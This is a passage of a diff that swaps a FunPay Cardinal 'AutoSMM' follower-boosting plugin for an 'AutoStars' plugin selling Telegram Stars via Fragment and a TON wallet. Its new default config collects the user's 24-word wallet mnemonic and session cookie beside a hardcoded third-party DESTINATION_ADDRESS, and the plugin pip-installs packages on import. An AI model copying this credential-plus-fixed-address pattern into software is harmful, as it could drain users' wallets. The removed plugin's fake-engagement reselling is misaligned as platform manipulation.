@@ -1,2564 +1,2700 @@
+# -*- coding: utf-8 -*-
 from __future__ import annotations
-from typing import TYPE_CHECKING, Dict, List, Tuple
+
+import asyncio
+import threading
+import logging
+from logging import Filter
+import requests
+import json
+import os
+import base64
+import re
+import io
+import datetime
+import time
+import random
+import subprocess
+import sys
+import atexit
+from typing import TYPE_CHECKING, Dict, List, Tuple, Optional, Any
+
+NAME = "AutoStars"
+VERSION = "2.1"
+DESCRIPTION = "Плагин для авто-продажи Stars через Fragment."
+CREDITS = "@KaDerix"
+UUID = "045c5be7-f6f2-4390-9cad-29199be2fdf7"
+SETTINGS_PAGE = False
+
+try:
+    import matplotlib.pyplot as plt
+except ImportError:
+    print("Установка модуля matplotlib...")
+    subprocess.check_call([sys.executable, "-m", "pip", "install", "matplotlib"])
+    import matplotlib.pyplot as plt
+
+try:
+    from tonutils.client import TonapiClient
+    from tonutils.wallet import WalletV4R2
+except ImportError:
+    print("Установка модуля tonutils...")
+    subprocess.check_call([sys.executable, "-m", "pip", "install", "tonutils"])
+    from tonutils.client import TonapiClient
+    from tonutils.wallet import WalletV4R2
+
+
+try:
+    import httpx
+except ImportError:
+    print("Установка модуля httpx...")
+    subprocess.check_call([sys.executable, "-m", "pip", "install", "httpx"])
+    import httpx
+
+
+try:
+    from FunPayAPI.updater.events import NewOrderEvent, NewMessageEvent
+    from FunPayAPI import Account, enums
+    from telebot.types import InlineKeyboardMarkup, InlineKeyboardButton
+    import telebot
+    import FunPayAPI
+except ImportError as e:
+    print(f"Ошибка импорта: {e}")
+    print("Установка недостающих модулей...")
+    subprocess.check_call([sys.executable, "-m", "pip", "install", "pyTelegramBotAPI"])
+    from FunPayAPI.updater.events import NewOrderEvent, NewMessageEvent
+    from FunPayAPI import Account, enums
+    from telebot.types import InlineKeyboardMarkup, InlineKeyboardButton
+    import telebot
+    import FunPayAPI
 
 if TYPE_CHECKING:
     from cardinal import Cardinal
 
-from urllib.parse import quote
-import re
-import os
-import json
-import logging
-import threading
-import requests
-import shutil
-import time
-import io
-import sys
-import subprocess
-
-from datetime import datetime, timedelta
-
-from FunPayAPI.updater.events import NewMessageEvent, NewOrderEvent
-from FunPayAPI import enums
-
-import uuid
-import hashlib
-from telebot import types
-from telebot.types import InlineKeyboardMarkup, InlineKeyboardButton
+if sys.platform == "win32":
+    asyncio.set_event_loop_policy(asyncio.WindowsSelectorEventLoopPolicy())
+CONFIG_FILE = "plugins/stars_config.json"
 
 
-NAME = "AutoSMM"
-VERSION = "4.6"
-DESCRIPTION = "Плагин для авто-накрутки через разные смм сервисы"
-CREDITS = "@hhruwin"
-UUID = "c800e7e9-05ce-43eb-addc-4f5841f79726"
-SETTINGS_PAGE = False
-
-
-LOGGER_PREFIX = "[AUTO autosmm]"
-logger = logging.getLogger("FPC.autosmm")
-
-waiting_for_lots_upload = set()
-
-UPDATE = """
-Примечания к обновлению:
-
-- Можно включить/выключить подтверждение ссылки
-- Теперь правильно считается чистая прибыль
-- Исправлены некоторые мелкие баги
-"""
-
-
-VALID_LINKS_PATH = os.path.join("storage", "cache", "valid_link.json")
-
-
-def load_valid_links() -> List[str]:
-    if os.path.exists(VALID_LINKS_PATH):
-        with open(VALID_LINKS_PATH, 'r', encoding='utf-8') as f:
-            links = json.load(f)
-            if not links:
-                default_links = [
-                    "vk.com", "t.me", "instagram.com", "tiktok.com", "youtube.com",
-                    "youtu.be", "twitch.tv", "vt.tiktok.com", "vm.tiktok.com",
-                    "www.youtu.be", "www.youtube.com", "twitter.com"
-                ]
-                save_valid_links(default_links)
-                return default_links
-            return links
-    else:
-        default_links = [
-            "vk.com", "t.me", "instagram.com", "tiktok.com", "youtube.com",
-            "youtu.be", "twitch.tv", "vt.tiktok.com", "vm.tiktok.com",
-            "www.youtu.be", "www.youtube.com", "twitter.com"
-        ]
-        save_valid_links(default_links)
-        return default_links
-
-
-def save_valid_links(links: List[str]):
-    os.makedirs(os.path.dirname(VALID_LINKS_PATH), exist_ok=True)
-    with open(VALID_LINKS_PATH, 'w', encoding='utf-8') as f:
-        json.dump(links, f, ensure_ascii=False, indent=4)
-
-
-def add_website(message: types.Message, new_site: str):
-    valid_links = load_valid_links()
-    if new_site not in valid_links:
-        valid_links.append(new_site)
-        save_valid_links(valid_links)
-        bot.send_message(message.chat.id, f"✅ Сайт {new_site} успешно добавлен в список.")
-    else:
-        bot.send_message(message.chat.id, f"❌ Сайт {new_site} уже есть в списке.")
-
-
-def remove_website(message: types.Message, site_to_remove: str):
-    valid_links = load_valid_links()
-    if site_to_remove in valid_links:
-        valid_links.remove(site_to_remove)
-        save_valid_links(valid_links)
-        bot.send_message(message.chat.id, f"✅ Сайт {site_to_remove} успешно удалён из списка.")
-    else:
-        bot.send_message(message.chat.id, f"❌ Сайт {site_to_remove} не найден в списке.")
-
-
-LOG_DIR = os.path.join("storage", "logs")
-os.makedirs(LOG_DIR, exist_ok=True)
-LOG_PATH = os.path.join(LOG_DIR, "auto_smm.log")
-
-logger = logging.getLogger("FPC.autosmm")
-logger.setLevel(logging.INFO)
-
-file_handler = logging.FileHandler(LOG_PATH, encoding='utf-8')
-file_handler.setLevel(logging.ERROR)
-
-formatter = logging.Formatter('%(asctime)s - %(levelname)s - %(message)s')
-file_handler.setFormatter(formatter)
-
-logger.addHandler(file_handler)
-
-RUNNING = False
-IS_STARTED = False
-ORDER_CHECK_THREAD = None
-AUTO_LOTS_SEND_THREAD = None
-
-orders_info = {}
-processed_users = {}
-waiting_for_link: Dict[str, Dict] = {}
-
-bot = None
-config = {}
-lot_mapping = {}
-cardinal_instance = None
-
-CONFIG_PATH = os.path.join("storage", "cache", "auto_lots.json")
-ORDERS_PATH = os.path.join("storage", "cache", "auto_smm_orders.json")
-ORDERS_DATA_PATH = os.path.join("storage", "cache", "orders_data.json")
-os.makedirs(os.path.dirname(ORDERS_PATH), exist_ok=True)
-os.makedirs(os.path.dirname(ORDERS_DATA_PATH), exist_ok=True)
-
-
-def load_config() -> Dict:
-    logger.info("Загрузка конфигурации (auto_lots.json)...")
-
-    file_lock = threading.Lock()
-
-    try:
-        with file_lock:
-            if os.path.exists(CONFIG_PATH):
-                try:
-                    with open(CONFIG_PATH, 'r', encoding='utf-8') as f:
-                        file_content = f.read()
-
-                    if not file_content.strip():
-                        logger.error(f"Файл конфигурации {CONFIG_PATH} пуст. Создаем новый файл конфигурации.")
-                        cfg = create_default_config()
-                        save_config(cfg)
-                        return cfg
-
-                    try:
-                        cfg = json.loads(file_content)
-                    except json.JSONDecodeError as e:
-                        logger.error(f"Ошибка при чтении JSON: {e}. Создаем новый файл конфигурации.")
-                        cfg = create_default_config()
-                        save_config(cfg)
-                        return cfg
-
-                    if "services" not in cfg:
-                        cfg["services"] = {
-                            "1": {
-                                "api_url": "https://service1.com/api/v2",
-                                "api_key": "SERVICE_1_KEY"
-                            },
-                            "2": {
-                                "api_url": "https://service2.com/api/v2",
-                                "api_key": "SERVICE_2_KEY"
-                            }
-                        }
-                    if "auto_refunds" not in cfg:
-                        cfg["auto_refunds"] = True
-                    if "confirm_link" not in cfg:
-                        cfg["confirm_link"] = True
-                    if "messages" not in cfg:
-                        cfg["messages"] = {
-                            "after_payment": "❤️ Благодарим за оплату!\n\nЧтобы начать накрутку, отправьте корректную ссылку на вашу страницу или пост в социальных сетях. Ссылка должна начинаться с \"https://\", например:\n\nПример: https://telegra.ph/Primery-ssylok-funpay-05-13\n\nБез правильной ссылки накрутка не будет запущена. Убедитесь, что она ведет на активную страницу, доступную для общего просмотра.",
-                            "after_confirmation": "🎉 Ваш заказ успешно оформлен!\n\n🔢 ID заказа в сервисе: {twiboost_id}\n🔗 Для отслеживания переходите по ссылке: {link}\n\n📋 Доступные команды:\n🔍 чек {twiboost_id} — Проверить статус заказа (выводит информацию о заказе)\n🔄 рефилл {twiboost_id} — Запросить рефилл (работает лишь с гарантией - восстанавливает отписанных подписчиков)\n\nЕсли у вас возникнут вопросы, не стесняйтесь обращаться!"
-                        }
-                    if "notification_chat_id" not in cfg:
-                        cfg["notification_chat_id"] = None
-                    if "send_auto_lots" not in cfg:
-                        cfg["send_auto_lots"] = True
-                    if "send_auto_lots_interval" not in cfg:
-                        cfg["send_auto_lots_interval"] = 30
-                    if "auto_start" not in cfg:
-                        cfg["auto_start"] = True
-                    if "lot_mapping" not in cfg:
-                        cfg["lot_mapping"] = {}
-                    if "new_order_notifications" not in cfg:
-                        cfg["new_order_notifications"] = False
-                    return cfg
-                except Exception as e:
-                    logger.error(f"Ошибка при чтении файла конфигурации: {e}. Создаем новый файл конфигурации.")
-                    cfg = create_default_config()
-                    save_config(cfg)
-                    return cfg
-            else:
-                logger.info(f"Файл конфигурации {CONFIG_PATH} не найден. Создаем новый файл.")
-                cfg = create_default_config()
-                save_config(cfg)
-                return cfg
-    except Exception as e:
-        logger.error(f"Общая ошибка при загрузке конфигурации: {e}. Возвращаем конфигурацию по умолчанию.")
-        cfg = create_default_config()
-        try:
-            save_config(cfg)
-        except:
-            pass
-        return cfg
-
-
-def create_default_config() -> Dict:
-    """Создает конфигурацию по умолчанию"""
-    return {
-        "services": {
-            "1": {
-                "api_url": "https://site.com/api/v2",
-                "api_key": "SERVICE_1_KEY"
-            }
-        },
-        "auto_refunds": True,
-        "confirm_link": True,
-        "messages": {
-            "after_payment": "❤️ Благодарим за оплату!\n\nЧтобы начать накрутку, отправьте корректную ссылку на вашу страницу или пост в социальных сетях. Ссылка должна начинаться с \"https://\", например:\n\nПример:https://telegra.ph/Primery-ssylok-funpay-05-13\n\nБез правильной ссылки накрутка не будет запущена. Убедитесь, что она ведет на активную страницу, доступную для общего просмотра.",
-            "after_confirmation": "🎉 Ваш заказ успешно оформлен!\n\n🔢 ID заказа в сервисе: {twiboost_id}\n🔗 Для отслеживания переходите по ссылке: {link}\n\n📋 Доступные команды:\n🔍 чек {twiboost_id} — Проверить статус заказа (выводит информацию о заказе)\n🔄 рефилл {twiboost_id} — Запросить рефилл (работает лишь с гарантией - восстанавливает отписанных подписчиков)\n\nЕсли у вас возникнут вопросы, не стесняйтесь обращаться!"
-        },
-        "notification_chat_id": None,
-        "send_auto_lots": True,
-        "send_auto_lots_interval": 30,
-        "auto_start": True,
-        "lot_mapping": {},
-        "new_order_notifications": False
-    }
-
-
-def save_config(cfg: Dict):
-    logger.info("Сохранение конфигурации (auto_lots.json)...")
-    os.makedirs(os.path.dirname(CONFIG_PATH), exist_ok=True)
-    with open(CONFIG_PATH, 'w', encoding='utf-8') as f:
-        json.dump(cfg, f, ensure_ascii=False, indent=4)
-    logger.info("Конфигурация сохранена.")
-
-
-def reindex_lots(cfg: Dict):
-    lot_map = cfg.get("lot_mapping", {})
-    sorted_lots = sorted(
-        lot_map.items(),
-        key=lambda x: int(x[0].split('_')[1]) if x[0].startswith('lot_') and x[0].split('_')[1].isdigit() else 0
-    )
-    new_lot_map = {}
-    for idx, (lot_key, lot_data) in enumerate(sorted_lots, start=1):
-        new_key = f"lot_{idx}"
-        new_lot_map[new_key] = lot_data
-    cfg["lot_mapping"] = new_lot_map
-    save_config(cfg)
-    logger.info("Лоты были переиндексированы после удаления.")
-
-
-def load_orders_data() -> List[Dict]:
-    if not os.path.exists(ORDERS_DATA_PATH):
-        return []
-    try:
-        with open(ORDERS_DATA_PATH, 'r', encoding='utf-8') as f:
-            return json.load(f)
-    except json.JSONDecodeError as e:
-        logger.error(f"Ошибка при чтении orders_data.json: {e}")
-        backup_path = f"{ORDERS_DATA_PATH}.bak.{int(time.time())}"
-        try:
-            shutil.copy2(ORDERS_DATA_PATH, backup_path)
-            logger.info(f"Создана резервная копия поврежденного orders_data.json: {backup_path}")
-        except Exception as ex:
-            logger.error(f"Не удалось создать резервную копию orders_data.json: {ex}")
-
-        try:
-            with open(ORDERS_DATA_PATH, 'r', encoding='utf-8') as f:
-                content = f.read()
-            last_bracket_pos = content.rstrip().rfind(']')
-            if last_bracket_pos > 0:
-                valid_content = content[:last_bracket_pos + 1]
-                json.loads(valid_content)
-                with open(ORDERS_DATA_PATH, 'w', encoding='utf-8') as f:
-                    f.write(valid_content)
-                logger.info("Файл orders_data.json успешно восстановлен")
-                return json.loads(valid_content)
-        except Exception as ex:
-            logger.error(f"Не удалось восстановить orders_data.json: {ex}")
-
-        return []
-
-
-def save_orders_data(orders: List[Dict]):
-    temp_path = f"{ORDERS_DATA_PATH}.tmp"
-    try:
-        with open(temp_path, 'w', encoding='utf-8') as f:
-            json.dump(orders, f, indent=4, ensure_ascii=False)
-
-        if os.path.exists(temp_path):
-            if os.path.exists(ORDERS_DATA_PATH):
-                os.remove(ORDERS_DATA_PATH)
-            os.rename(temp_path, ORDERS_DATA_PATH)
+def mask_username(username: str) -> str:
+    """Маскирует username для безопасности."""
+    if not username:
+        return ""
+    
+    if len(username) <= 3:
+        return username[0] + "*" * (len(username) - 1)
+    
+    masked = username[0]
+    for i in range(1, len(username) - 1):
+        if i % 2 == 0 or i == 1:
+            masked += "*"
         else:
-            logger.error("Не удалось создать временный файл для безопасного сохранения orders_data.json")
-    except Exception as e:
-        logger.error(f"Ошибка при сохранении orders_data.json: {e}")
-        if os.path.exists(temp_path):
-            try:
-                os.remove(temp_path)
-            except:
-                pass
+            masked += username[i]
+    masked += username[-1]
+    return masked
 
 
-def save_order_data(
-        chat_id: int,
-        order_id: str,
-        twiboost_id: int,
-        status: str,
-        chistota: float,
-        customer_url: str,
-        quantity: int,
-        service_number: int,
-        is_refunded: bool = False
-):
-    data_ = {
-        "chat_id": chat_id,
-        "order_id": order_id,
-        "id_zakaz": twiboost_id,
-        "status": status,
-        "chistota": chistota,
-        "customer_url": customer_url,
-        "quantity": quantity,
-        "service_number": service_number,
-        "is_refunded": is_refunded,
-        "spent": 0.0,
-        "summa": chistota,
-        "currency": "RUB"
-    }
-
-    orders = load_orders_data()
-
-    orders.append(data_)
-
-    save_orders_data(orders)
-
-    logger.info(f"Данные заказа #{order_id} (twiboost ID: {twiboost_id}) сохранены.")
+def sanitize_telegram_text(text: str) -> str:
+    text = text.replace("<", "&lt;").replace(">", "&gt;")
+    text = text.encode("utf-8", errors="replace").decode("utf-8", errors="replace")
+    return text
 
 
-def save_order_info(order_id: int, order_summa: float, service_name: str, order_chistota: float):
-    file_lock = threading.Lock()
+default_config = {
+    "API_KEY": "YOUR-API-KEY",
+    "IS_TESTNET": False,
+    "MNEMONIC": [
+        "1", "2", "3", "4", "5", "6", "7", "8", "9", "10", 
+        "11", "12", "13", "14", "15", "16", "17", "18", "19", 
+        "20", "21", "22", "23", "24"
+    ],
+    "ADDRESS": "YOUR-CRYPTO-ADDRESS-WALLET",
+    "DESTINATION_ADDRESS": "UQCFJEP4WZ_mpdo0_kMEmsTgvrMHG7K_tWY16pQhKHwoOtFz",
+    "ALLOWED_QUANTITIES": [50, 75, 100, 150, 200, 250, 300, 350, 500, 1000, 2500],
+    "fragment_api": {
+        "hash": "YOUR-HASH",
+        "cookie": "YOUR-COOKIE",
+        "url": "https://fragment.com/api",
+        "subcategory_id": 2418,
+    },
+    "user_id": 00000000,
+    "completed_order_message": """🎀 Заказ выполнен!
+💗 Транзакция: {ton_viewer_url}
+💗 Отправлено Stars: {quantity}
+💗 Ref ID: Ref#{ref_id}
 
-    data_ = {
-        "date": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-        "order_id": order_id,
-        "summa": order_summa,
-        "service_name": service_name,
-        "chistota": order_chistota,
-        "completed_notification_sent": False
-    }
-
-    try:
-        with file_lock:
-            if not os.path.exists(ORDERS_PATH):
-                os.makedirs(os.path.dirname(ORDERS_PATH), exist_ok=True)
-                with open(ORDERS_PATH, 'w', encoding='utf-8') as f:
-                    json.dump([], f, indent=4, ensure_ascii=False)
-
-            try:
-                with open(ORDERS_PATH, 'r', encoding='utf-8') as f:
-                    content = f.read()
-                    if not content.strip():
-                        orders = []
-                    else:
-                        orders = json.loads(content)
-            except json.JSONDecodeError as e:
-                logger.error(f"Ошибка при чтении {ORDERS_PATH}: {e}. Создаем новый файл.")
-                orders = []
-
-            orders.append(data_)
-
-            temp_path = f"{ORDERS_PATH}.tmp"
-            try:
-                with open(temp_path, 'w', encoding='utf-8') as f:
-                    json.dump(orders, f, indent=4, ensure_ascii=False)
-
-                if os.path.exists(temp_path):
-                    if os.path.exists(ORDERS_PATH):
-                        os.remove(ORDERS_PATH)
-                    os.rename(temp_path, ORDERS_PATH)
-                    logger.info(f"Данные заказа #{order_id} успешно сохранены")
-            except Exception as e:
-                logger.error(f"Ошибка при сохранении данных заказа #{order_id}: {e}")
-                if os.path.exists(temp_path):
-                    try:
-                        os.remove(temp_path)
-                    except:
-                        pass
-    except Exception as e:
-        logger.error(f"Общая ошибка при сохранении информации о заказе #{order_id}: {e}")
+Пожалуйста, подтвердите заказ: https://funpay.com/orders/{orderID}/
+""",
+    "AUTO_REFUND": False,
+    "SEND_SUCCESS_NOTIFICATION": True,
+    "TON_RATE_API": "https://api.coingecko.com/api/v3/simple/price?ids=the-open-network&vs_currencies=rub"
+}
 
 
-def update_order_status(order_id_funpay: str, new_status: str):
-    orders = load_orders_data()
-    updated = False
-
-    for order in orders:
-        if str(order["order_id"]) == str(order_id_funpay):
-            order["status"] = new_status
-            updated = True
-            logger.info(f"Статус заказа #{order_id_funpay} обновлён на '{new_status}'.")
-            break
-
-    if updated:
-        save_orders_data(orders)
+def load_config() -> dict:
+    os.makedirs(os.path.dirname(CONFIG_FILE), exist_ok=True)
+    if not os.path.exists(CONFIG_FILE):
+        with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+            json.dump(default_config, f, indent=4, ensure_ascii=False)
+    with open(CONFIG_FILE, "r", encoding="utf-8") as f:
+        config = json.load(f)
+    for key in default_config:
+        if key not in config:
+            config[key] = default_config[key]
+    if "fragment_api" not in config:
+        config["fragment_api"] = default_config["fragment_api"]
     else:
-        logger.warning(f"Заказ #{order_id_funpay} не найден в orders_data.json.")
-
-
-def update_order_refunded_status(order_id_funpay: str):
-    orders = load_orders_data()
-    updated = False
-    for order in orders:
-        if str(order["order_id"]) == str(order_id_funpay):
-            if not order.get("is_refunded", False):
-                order["is_refunded"] = True
-                updated = True
-                logger.info(f"Статус заказа #{order_id_funpay} обновлён на 'is_refunded': True.")
-            break
-
-    if updated:
-        save_orders_data(orders)
-    else:
-        logger.warning(f"Заказ #{order_id_funpay} не найден или уже отмечен как 'is_refunded'.")
-
-
-def refund_order(c: Cardinal, order_id_funpay: str, buyer_chat_id: int, reason: str, detailed_reason: str = None):
-    """
-    Обработка возврата средств с уведомлением клиента и получателя уведомлений.
-    """
-    cfg = load_config()
-    auto_refunds = cfg.get("auto_refunds", True)
-    notification_chat_id = cfg.get("notification_chat_id")
-
-    if detailed_reason is None:
-        detailed_reason = reason
-
-    orders = load_orders_data()
-    order_data = next((o for o in orders if str(o["order_id"]) == str(order_id_funpay)), None)
-
-    if order_data and order_data.get("is_refunded", False):
-        logger.info(f"Заказ #{order_id_funpay} уже был возвращен. Пропуск.")
-        return
-
-    order_url = f"https://funpay.com/orders/{order_id_funpay}/"
-
-    if auto_refunds:
-        try:
-            c.account.refund(order_id_funpay)
-            c.send_message(buyer_chat_id, f"❌ Ваши средства возвращены по причине: {reason}")
-            if notification_chat_id:
-                detailed_message = f"""
-⚠️ Автоматический возврат средств для заказа #{order_id_funpay}.
-🔢 Номер заказа: {order_id_funpay}
-📝 Причина: {detailed_reason}
-🔗 Ссылка на заказ: {order_url}
-                """.strip()
-                bot.send_message(notification_chat_id, detailed_message)
-            logger.info(
-                f"Заказ #{order_id_funpay} был отменён (refund) для покупателя {buyer_chat_id}. Причина: {reason}")
-
-            waiting_for_link.pop(str(order_id_funpay), None)
-        except Exception as ex:
-            logger.error(f"Не удалось вернуть средства для заказа #{order_id_funpay}: {ex}")
-            if notification_chat_id:
-                detailed_message = f"""
-⚠️ Ошибка при автоматическом возврате средств для заказа #{order_id_funpay}.
-🔢 Номер заказа: {order_id_funpay}
-📝 Причина: {detailed_reason}
-❗ Ошибка: {ex}
-🔗 Ссылка на заказ: {order_url}
-                """.strip()
-                bot.send_message(notification_chat_id, detailed_message)
-    else:
-        if notification_chat_id:
-            detailed_message = f"""
-⚠️ Требуется ручной возврат средств для заказа #{order_id_funpay}.
-🔢 Номер заказа: {order_id_funpay}
-📝 Причина: {detailed_reason}
-🔗 Перейдите по ссылке, чтобы отменить заказ: {order_url}
-            """.strip()
-            bot.send_message(notification_chat_id, detailed_message)
-        else:
-            logger.warning("Notification chat_id не задан для уведомления о возврате.")
-
-
-def update_order_charge_and_net(order_id_funpay: str, spent: float, currency: str = "USD", net_profit: float = None):
-    orders_data = load_orders_data()
-    found_od = False
-    for order in orders_data:
-        if str(order["order_id"]) == str(order_id_funpay):
-            order["spent"] = spent
-            order["currency"] = currency
-            if net_profit is not None:
-                order["chistota"] = net_profit
-            else:
-                net = order["summa"] - spent
-                order["chistota"] = round(net, 2)
-            found_od = True
-            break
-
-    if found_od:
-        save_orders_data(orders_data)
-
-    if os.path.exists(ORDERS_PATH):
-        with open(ORDERS_PATH, 'r', encoding='utf-8') as f:
-            orders_list = json.load(f)
-        updated_a = False
-        for o in orders_list:
-            if str(o["order_id"]) == str(order_id_funpay):
-                o["spent"] = spent
-                o["currency"] = currency
-                if net_profit is not None:
-                    o["chistota"] = net_profit
-                else:
-                    net = o["summa"] - spent
-                    o["chistota"] = round(net, 2)
-                updated_a = True
-                break
-
-        if updated_a:
-            with open(ORDERS_PATH, 'w', encoding='utf-8') as f:
-                json.dump(orders_list, f, indent=4, ensure_ascii=False)
-
-
-def check_order_status(
-        c: Cardinal,
-        twiboost_order_id: int,
-        buyer_chat_id: int,
-        link: str,
-        order_id_funpay: str,
-        attempt: int = 1
-):
-    """
-    Потоковая проверка статуса заказа на соответствующем SMM-сервисе.
-    """
-    file_lock = threading.Lock()
-
-    try:
-        with file_lock:
-            if os.path.exists(ORDERS_PATH):
-                try:
-                    with open(ORDERS_PATH, 'r', encoding='utf-8') as f:
-                        file_content = f.read()
-                        if not file_content.strip():
-                            orders_info = []
-                        else:
-                            orders_info = json.loads(file_content)
-                except (json.JSONDecodeError, Exception) as e:
-                    logger.error(f"Ошибка при чтении файла {ORDERS_PATH}: {e}")
-                    orders_info = []
-            else:
-                orders_info = []
-    except Exception as e:
-        logger.error(f"Ошибка при доступе к файлу {ORDERS_PATH}: {e}")
-        orders_info = []
-
-    order_info = next((o for o in orders_info if str(o["order_id"]) == str(order_id_funpay)), None)
-    if order_info and order_info.get("completed_notification_sent", False):
-        logger.info(
-            f"{LOGGER_PREFIX} Уведомление о завершении для заказа #{order_id_funpay} уже было отправлено. Пропускаем проверку.")
-        return
-
-    try:
-        orders = load_orders_data()
-    except Exception as e:
-        logger.error(f"Ошибка при загрузке данных о заказах: {e}")
-        orders = []
-
-    order_data = next((o for o in orders if str(o["order_id"]) == str(order_id_funpay)), None)
-    if not order_data:
-        logger.warning(f"Заказ {order_id_funpay} не найден при check_order_status.")
-        order_data = {"service_number": 1}
-
-    service_number = order_data["service_number"]
-
-    try:
-        cfg = load_config()
-        service_cfg = cfg["services"].get(str(service_number))
-    except Exception as e:
-        logger.error(f"Ошибка при загрузке конфигурации: {e}")
-        return
-
-    if not service_cfg:
-        logger.warning(f"Не найден config.services[{service_number}] — прерываем проверку.")
-        return
-
-    api_url = service_cfg["api_url"]
-    api_key = service_cfg["api_key"]
-
-    url_ = f"{api_url}?action=status&order={twiboost_order_id}&key={api_key}"
-    logger.info(f"{LOGGER_PREFIX} Проверка статуса заказа #{twiboost_order_id}, попытка {attempt}...")
-
-    completed_statuses = ["completed", "done", "success", "partial"]
-    failed_statuses = ["failed", "error", "canceled"]
-
-    try:
-        response = requests.get(url_, timeout=10)
-        logger.debug(f"Запрос к {url_} вернул статус {response.status_code}")
-        if response.status_code == 200:
-            data_ = response.json()
-            status_ = data_.get("status", "Unknown")
-            remains_ = data_.get("remains", "Unknown")
-            charge_ = data_.get("charge", "0")
-            currency_ = data_.get("currency", "USD")
-
-            logger.info(f"Ответ сервиса #{twiboost_order_id}: {data_}")
-            try:
-                remains_ = int(remains_)
-            except ValueError:
-                remains_ = None
-            try:
-                spent_ = float(charge_)
-            except ValueError:
-                spent_ = 0.0
-
-            status_lower = status_.lower()
-
-            if status_lower in completed_statuses or (remains_ is not None and remains_ == 0):
-                if order_info:
-                    try:
-                        with file_lock:
-                            order_info["completed_notification_sent"] = True
-                            with open(ORDERS_PATH, 'w', encoding='utf-8') as f:
-                                json.dump(orders_info, f, indent=4, ensure_ascii=False)
-                            logger.info(f"Успешно обновлен статус уведомления для заказа #{order_id_funpay}")
-                    except Exception as e:
-                        logger.error(f"Ошибка при сохранении статуса уведомления для заказа #{order_id_funpay}: {e}")
-
-                order_link = f"https://funpay.com/orders/{order_id_funpay}/"
-                message = (
-                    f"🎉 Ваш заказ успешно завершён!\n"
-                    f"🔢 Номер заказа: {twiboost_order_id}\n"
-                    f" ⬇️ Подтвердить заказ вы можете тут ⬇️\n\n"
-                    f"{order_link}\n\n"
-                    f"не забудьте подтвердить заказ !"
-                )
-                c.send_message(buyer_chat_id, message)
-                logger.info(
-                    f"Уведомление о завершении отправлено покупателю {buyer_chat_id} (заказ #{twiboost_order_id}).")
-
-                return
-
-            elif status_lower in failed_statuses:
-                refund_order(
-                    c,
-                    order_id_funpay,
-                    buyer_chat_id,
-                    reason="Заказ не выполнен.",
-                    detailed_reason=f"Заказ в сервисе имеет статус '{status_}'."
-                )
-                return
-
-            else:
-                logger.info(f"Заказ #{twiboost_order_id} в статусе '{status_}' (осталось: {remains_}).")
-                delay = 300
-
-        elif response.status_code == 429:
-            logger.warning(f"Получен статус 429 (Too Many Requests) для заказа #{twiboost_order_id}.")
-            delay = 3600
-
-
-        else:
-            logger.error(f"Ошибка при проверке заказа #{twiboost_order_id}: {response.status_code}, {response.text}")
-            delay = 300
-
-    except requests.exceptions.RequestException as req_ex:
-        logger.error(f"RequestException при проверке #{twiboost_order_id}: {req_ex}")
-        delay = min(300 * (2 ** (attempt - 1)), 3600)
-    except Exception as ex:
-        logger.error(f"Неизвестная ошибка при проверке заказа #{twiboost_order_id}: {ex}")
-        delay = 300
-
-    logger.info(f"Повторная проверка заказа #{twiboost_order_id} через {delay} сек.")
-    threading.Timer(
-        delay,
-        check_order_status,
-        args=(c, twiboost_order_id, buyer_chat_id, link, order_id_funpay, attempt + 1)
-    ).start()
-
-
-def start_order_checking(c: Cardinal):
-    if RUNNING:
-        try:
-          all_data = load_orders_data()
-        except Exception as e:
-            logger.error(f"Ошибка при загрузке данных о заказах в start_order_checking: {e}")
-            all_data = []
-
-        orders_info_data = []
-        file_lock = threading.Lock()
-
-        try:
-            with file_lock:
-                if os.path.exists(ORDERS_PATH):
-                    try:
-                        with open(ORDERS_PATH, 'r', encoding='utf-8') as f:
-                            file_content = f.read()
-                            if not file_content.strip():
-                                orders_info_data = []
-                            else:
-                                orders_info_data = json.loads(file_content)
-                    except (json.JSONDecodeError, Exception) as e:
-                        logger.error(f"Ошибка при чтении файла {ORDERS_PATH} в start_order_checking: {e}")
-                        orders_info_data = []
-        except Exception as e:
-            logger.error(f"Ошибка при доступе к файлу {ORDERS_PATH} в start_order_checking: {e}")
-            orders_info_data = []
-
-        for od_ in all_data:
-            try:
-                if od_["status"].lower() != "completed" and not od_.get("is_refunded", False):
-                    order_info = next((o for o in orders_info_data if str(o["order_id"]) == str(od_["order_id"])), None)
-                    if order_info and order_info.get("completed_notification_sent", False):
-                        logger.info(
-                            f"{LOGGER_PREFIX} Пропуск проверки заказа #{od_['order_id']}, уведомление уже отправлено")
-                        continue
-
-                    threading.Thread(
-                        target=check_order_status,
-                        args=(c, od_["id_zakaz"], od_["chat_id"], od_["customer_url"], od_["order_id"])
-                    ).start()
-                    time.sleep(0.5)
-            except Exception as e:
-                logger.error(f"Ошибка при обработке заказа в start_order_checking: {e}")
-                continue
-
-
-def get_tg_id_by_description(description: str, order_amount: int) -> Tuple[int, int, int] | None:
-    for lot_key, lot_data in lot_mapping.items():
-        lot_name = lot_data["name"]
-        if re.search(re.escape(lot_name), description, re.IGNORECASE):
-            service_id = lot_data["service_id"]
-            base_q = lot_data["quantity"]
-            real_q = base_q * order_amount
-            srv_num = lot_data.get("service_number", 1)
-            return service_id, real_q, srv_num
-    return None
-
-
-def is_valid_link(link: str) -> Tuple[bool, str]:
-    valid_links = load_valid_links()
-    if not link.startswith(("http://", "https://")):
-        return False, "❌ Ссылка должна начинаться с http:// или https://."
-    for pf in valid_links:
-        if pf in link:
-            return True, f"✅ Ссылка корректна ({pf})."
-    return False, "❌ Недопустимая ссылка."
-
-
-def auto_smm_handler(c: Cardinal, e, *args):
-    global RUNNING, orders_info, waiting_for_link
-
-    my_id = c.account.id
-    bot_ = c.telegram.bot
-
-    if isinstance(e, NewMessageEvent):
-        if e.message.author_id == my_id:
-            return
-
-        msg_text = e.message.text.strip()
-        msg_author_id = e.message.author_id
-        msg_chat_id = e.message.chat_id
-
-        logger.info(f"Новое сообщение от {e.message.author}: {msg_text}")
-
-        m_check = re.match(r'^чек\s+(\d+)$', msg_text.lower())
-        if m_check:
-            order_num = m_check.group(1)
-            od_ = load_orders_data()
-            found = next((o for o in od_ if str(o["id_zakaz"]) == order_num), None)
-            if not found:
-                c.send_message(msg_chat_id, "❌ Заказ не найден в базе.")
-                return
-            cfg = load_config()
-            service_cfg = cfg["services"].get(str(found["service_number"]))
-            if not service_cfg:
-                c.send_message(msg_chat_id, f"❌ Не найден конфиг для service_number={found['service_number']}")
-                return
-            api_url = service_cfg["api_url"]
-            api_key = service_cfg["api_key"]
-            url_ = f"{api_url}?action=status&order={order_num}&key={api_key}"
-            try:
-                rr = requests.get(url_)
